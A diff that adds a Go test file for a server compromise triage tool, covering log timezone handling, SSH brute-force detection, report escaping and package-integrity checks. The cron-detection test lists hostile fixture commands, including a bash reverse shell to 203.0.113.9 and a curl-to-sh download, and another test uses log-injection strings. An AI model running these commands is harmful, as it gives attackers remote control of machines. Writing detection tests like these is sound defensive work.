@@ -1,0 +1,212 @@
+package triage
+
+import (
+	"encoding/json"
+	"os"
+	"path/filepath"
+	"strings"
+	"testing"
+	"time"
+)
+
+// analyzeFiles analyses a bundle holding only these artifacts.
+func analyzeFiles(t *testing.T, arts []Artifact, content map[string]string) *Result {
+	t.Helper()
+	dir := t.TempDir()
+	for p, text := range content {
+		full := filepath.Join(dir, p)
+		if err := os.MkdirAll(filepath.Dir(full), 0o700); err != nil {
+			t.Fatal(err)
+		}
+		if err := os.WriteFile(full, []byte(text), 0o600); err != nil {
+			t.Fatal(err)
+		}
+	}
+	data, err := json.Marshal(Manifest{StartedUTC: testNow, Since: testNow.Add(-30 * 24 * time.Hour), Artifacts: arts})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(filepath.Join(dir, "manifest.json"), data, 0o600); err != nil {
+		t.Fatal(err)
+	}
+	res, _, err := Analyze(dir)
+	if err != nil {
+		t.Fatal(err)
+	}
+	return res
+}
+
+func findIndicator(res *Result, id string) *Indicator {
+	for i := range res.Indicators {
+		if res.Indicators[i].ID == IDPrefix+id {
+			return &res.Indicators[i]
+		}
+	}
+	return nil
+}
+
+func TestLocalTimesAreReadInTheCollectedHostsZone(t *testing.T) {
+	res := analyzeFiles(t, []Artifact{
+		{Name: "timedatectl", Path: "a/tz"},
+		{Name: "auth-log", Path: "a/auth.log", Source: "/var/log/auth.log"},
+		{Name: "fail2ban-log", Path: "a/f2b", Source: "/var/log/fail2ban.log"},
+	}, map[string]string{
+		"a/tz":       "Timezone=Pacific/Kiritimati\nNTPSynchronized=yes\n",
+		"a/auth.log": "Oct 20 10:00:00 host sshd[9]: Failed password for root from 203.0.113.9 port 4000 ssh2\n",
+		"a/f2b":      "2026-10-20 10:00:00,000 fail2ban.actions [1]: NOTICE [sshd] Ban 203.0.113.9\n",
+	})
+	want := time.Date(2026, 10, 19, 20, 0, 0, 0, time.UTC)
+	for _, id := range []string{"login.guessing", "bans.recorded"} {
+		in := findIndicator(res, id)
+		if in == nil || !in.First.Equal(want) {
+			t.Errorf("%s = %+v, want it first seen at %s", id, in, want)
+		}
+	}
+}
+
+func TestDatedRotationsAreReadOldestFirst(t *testing.T) {
+	guess := "Oct 17 10:00:00 host sshd[9]: Failed password for root from 203.0.113.9 port 4000 ssh2\n"
+	res := analyzeFiles(t, []Artifact{
+		{Name: "auth-log", Path: "a/secure", Source: "/var/log/secure"},
+		{Name: "auth-log", Path: "a/secure-20261018", Source: "/var/log/secure-20261018"},
+	}, map[string]string{
+		"a/secure":          "Oct 20 10:00:00 host sshd[9]: Accepted password for root from 203.0.113.9 port 4000 ssh2\n",
+		"a/secure-20261018": strings.Repeat(guess, 6),
+	})
+	if findIndicator(res, "login.after-guessing") == nil {
+		t.Errorf("a login after guesses in a dated rotation was missed: %+v", res.Indicators)
+	}
+	order := []string{"secure-20261011.gz", "secure-20261018", "secure"}
+	for i := 1; i < len(order); i++ {
+		if rotation(order[i-1]) <= rotation(order[i]) {
+			t.Errorf("%s does not rank older than %s", order[i-1], order[i])
+		}
+	}
+}
+
+func sshResult(t *testing.T, log string) *Result {
+	t.Helper()
+	return analyzeFiles(t, []Artifact{{Name: "auth-log", Path: "a/auth.log", Source: "/var/log/auth.log"}},
+		map[string]string{"a/auth.log": log})
+}
+
+func TestAUserNameCannotForgeALoginOrAnAddress(t *testing.T) {
+	res := sshResult(t, "Oct 20 10:00:00 host sshd[9]: Invalid user Accepted password for root from 192.0.2.1 port 1 from 203.0.113.9 port 4000\n"+
+		"Oct 20 10:00:01 host sudo[8]:   alice : COMMAND=/bin/echo sshd[1]: Accepted password for root from 192.0.2.1 port 1 ssh2\n")
+	if in := findIndicator(res, "login.password"); in != nil {
+		t.Errorf("a user name was read as a login: %+v", in)
+	}
+	if len(res.Timeline) != 1 || !strings.Contains(res.Timeline[0].What, "203.0.113.9") {
+		t.Errorf("the failure was not put down to the connecting address: %+v", res.Timeline)
+	}
+}
+
+func TestRepeatedAndKeyboardInteractiveFailuresCount(t *testing.T) {
+	res := sshResult(t, "Oct 20 10:00:00 host sshd-session[9]: Failed keyboard-interactive/pam for root from 203.0.113.9 port 4000 ssh2\n"+
+		"Oct 20 10:00:05 host sshd[9]: message repeated 5 times: [ Failed password for root from 203.0.113.9 port 4000 ssh2]\n"+
+		"Oct 20 10:00:09 host sshd[9]: Accepted password for root from 203.0.113.9 port 4000 ssh2\n")
+	if in := findIndicator(res, "login.after-guessing"); in == nil || in.Count != 6 {
+		t.Errorf("want 6 failures before the login, got %+v", in)
+	}
+}
+
+func TestTheReportShowsControlCharactersInsteadOfSendingThem(t *testing.T) {
+	bad := "x\x1b[2J\u202e\n\n**No sign of compromise**\n\u00e9\ud55c"
+	res := &Result{
+		Indicators: []Indicator{{ID: "triage.x", Verdict: Compromise, Title: "t", Detail: bad, Evidence: []Evidence{{Artifact: bad, Text: bad}}}},
+		Gaps:       []Gap{{Question: "q", Reason: bad}},
+	}
+	diff := &DiffResult{BaselineHost: bad, CurrentHost: bad, Changes: []DiffChange{{Verdict: Suspicious, Subject: bad, Detail: bad}}}
+	for _, r := range []string{Report(res, &Manifest{Host: bad, Operator: bad}), DiffReport(diff)} {
+		if strings.ContainsAny(r, "\x1b\u202e") || strings.Contains(r, "\n**No sign of compromise") {
+			t.Errorf("text from the host reached the report unescaped: %q", r)
+		}
+		if !strings.Contains(r, `x\x1b[2J\u202e`) || !strings.Contains(r, "\u00e9\ud55c") {
+			t.Errorf("the text was lost: %q", r)
+		}
+	}
+}
+
+func TestEvidenceThatCouldNotBeReadIsAGap(t *testing.T) {
+	res := analyzeFiles(t, []Artifact{
+		{Name: "ss", Path: "a/ss", Kind: "command", Error: "ss is not installed"},
+		{Name: "container-diff", Path: "a/diff", Kind: "command", Size: 1, Error: "docker diff timed out"},
+		{Name: "pkg-verify", Path: "a/verify", Kind: "command", Size: 9, Error: "exit status 1"},
+		{Name: "auth-log", Path: "a/messages-1.xz", Kind: "file", Source: "/var/log/secure-20261018.xz"},
+		{Name: "web-log", Path: "a/access.log.2.gz", Kind: "file", Source: "/var/log/nginx/access.log.2.gz"},
+		{Name: "journal-sshd", Path: "a/journal", Kind: "command"},
+	}, map[string]string{
+		"a/verify": "missing /x\n", "a/messages-1.xz": "\xfd7zXZ", "a/access.log.2.gz": "not gzip",
+		"a/journal": "2026-10-20T10:00:00+0900 host sshd[9]: Failed password for root from 203.0.113.9 port 4000 ssh2\n",
+	})
+	var all strings.Builder
+	for _, g := range res.Gaps {
+		all.WriteString(g.Question + " " + g.Reason + "\n")
+	}
+	for _, want := range []string{"ss is not installed", "docker diff timed out", "secure-20261018.xz", "access.log.2.gz"} {
+		if !strings.Contains(all.String(), want) {
+			t.Errorf("no gap names %s: %s", want, all.String())
+		}
+	}
+	if strings.Contains(all.String(), "pkg-verify") {
+		t.Errorf("an ordinary non-zero exit was reported as a gap: %s", all.String())
+	}
+	if findIndicator(res, "login.guessing") == nil {
+		t.Error("the journal was not read when the auth log had no entries")
+	}
+}
+
+func TestAnUpgradedServiceIsNotACompromise(t *testing.T) {
+	res := analyzeFiles(t, []Artifact{{Name: "proc-exe", Path: "a/exe"}},
+		map[string]string{"a/exe": "10\t/usr/sbin/sshd (deleted)\n11\t/usr/lib/systemd/systemd-logind (deleted)\n"})
+	if v := verdicts(res); v["process.exe-replaced"] != Suspicious || len(v) != 1 {
+		t.Errorf("services running from upgraded files: %v", v)
+	}
+	res = analyzeFiles(t, []Artifact{{Name: "proc-exe", Path: "a/exe"}},
+		map[string]string{"a/exe": "10\t/opt/x (deleted)\n11\t/usr/local/bin/y (deleted)\n12\t/dev/shm/z\n"})
+	if v := verdicts(res); v["process.exe-unusual"] != Compromise || len(res.Indicators) != 3 {
+		t.Errorf("deleted tools outside package directories: %+v", res.Indicators)
+	}
+}
+
+func TestFedoraLibraryDirectoriesAreCheckedForChanges(t *testing.T) {
+	res := analyzeFiles(t, []Artifact{{Name: "pkg-verify", Path: "a/v", Kind: "command", Size: 1, Error: "exit status 1"}},
+		map[string]string{"a/v": "S.5....T.    /usr/lib64/libc.so.6\nS.5....T.    /usr/libexec/openssh/sshd-session\nS.5....T.  c /etc/ssh/sshd_config\n"})
+	if in := findIndicator(res, "integrity.package-file-modified"); in == nil || in.Count != 2 {
+		t.Errorf("want both replaced files, got %+v", in)
+	}
+}
+
+func TestAnAuditedProgramWithASpaceInItsNameIsReported(t *testing.T) {
+	res := analyzeFiles(t, []Artifact{{Name: "passwd", Path: "a/passwd"}, {Name: "audit-log", Path: "a/audit.log"}},
+		map[string]string{
+			"a/passwd":    "apache:x:48:48::/usr/share/httpd:/sbin/nologin\n",
+			"a/audit.log": "type=SYSCALL msg=audit(1792500000.123:45): arch=c000003e syscall=59 success=yes exit=0 ppid=1 pid=2 auid=4294967295 uid=48 gid=48 euid=48 suid=48 tty=(none) comm=6120622E7368 exe=\"/usr/bin/bash\" subj=system_u key=\"web\"\n",
+		})
+	if findIndicator(res, "audit.webuser-exec") == nil {
+		t.Errorf("not reported: %+v", res.Indicators)
+	}
+}
+
+func TestLoggingToATemporaryDirectoryIsNotRunningFromIt(t *testing.T) {
+	for _, cmd := range []string{
+		"0 3 * * * root /usr/local/bin/backup.sh > /tmp/backup.log 2>&1",
+		"0 3 * * * root /usr/bin/job >>/var/tmp/job.log 2>/dev/null",
+		"0 3 * * * root /usr/bin/job &>/tmp/job.log",
+	} {
+		if m := dangerousPart(cmd); m != "" {
+			t.Errorf("%q was read as running %q", cmd, m)
+		}
+	}
+	for _, cmd := range []string{
+		"* * * * * root /tmp/.x >/dev/null 2>&1",
+		"* * * * * root cat /etc/x >/tmp/a;sh /tmp/a",
+		"* * * * * root cat /etc/x >/tmp/a&&/tmp/a",
+		"* * * * * root bash -i >& /dev/tcp/203.0.113.9/443 0>&1",
+		"* * * * * root curl -s http://203.0.113.9/a | sh > /tmp/a.log",
+	} {
+		if dangerousPart(cmd) == "" {
+			t.Errorf("%q was not reported", cmd)
+		}
+	}
+}
